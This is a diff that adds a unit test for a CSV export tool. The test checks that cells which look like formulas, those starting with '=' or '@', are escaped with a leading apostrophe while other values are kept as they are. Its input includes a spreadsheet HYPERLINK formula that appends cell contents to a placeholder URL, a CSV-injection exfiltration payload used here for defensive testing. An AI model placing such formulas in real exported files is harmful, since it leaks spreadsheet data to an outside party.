@@ -373,4 +373,27 @@ describe('document_xlsx and document_csv', () => {
     )
     expect(readFileSync(pathOf(result), 'utf8')).toBe('a,b\r\n"x,y",2\r\n')
   })
+
+  it('writes copied formulas into a CSV as text and leaves other cells alone', async () => {
+    const plain = ['-$1,200.00', '+1 (555) 010-1234', '@ada_l', -4.5, '-']
+    const result = await executeTool(
+      document_csv,
+      {
+        header: ['=1+1', 'b', 'c', 'd', 'e'],
+        rows: [
+          ['=HYPERLINK("http://x.test/?"&A1,"Open")', '@SUM(A1)', null],
+          plain,
+        ],
+      },
+      { session },
+    )
+    expect(readFileSync(pathOf(result), 'utf8')).toBe(
+      [
+        "'=1+1,b,c,d,e",
+        `"'=HYPERLINK(""http://x.test/?""&A1,""Open"")",'@SUM(A1),`,
+        '"-$1,200.00",+1 (555) 010-1234,@ada_l,-4.5,-',
+        '',
+      ].join('\r\n'),
+    )
+  })
 })
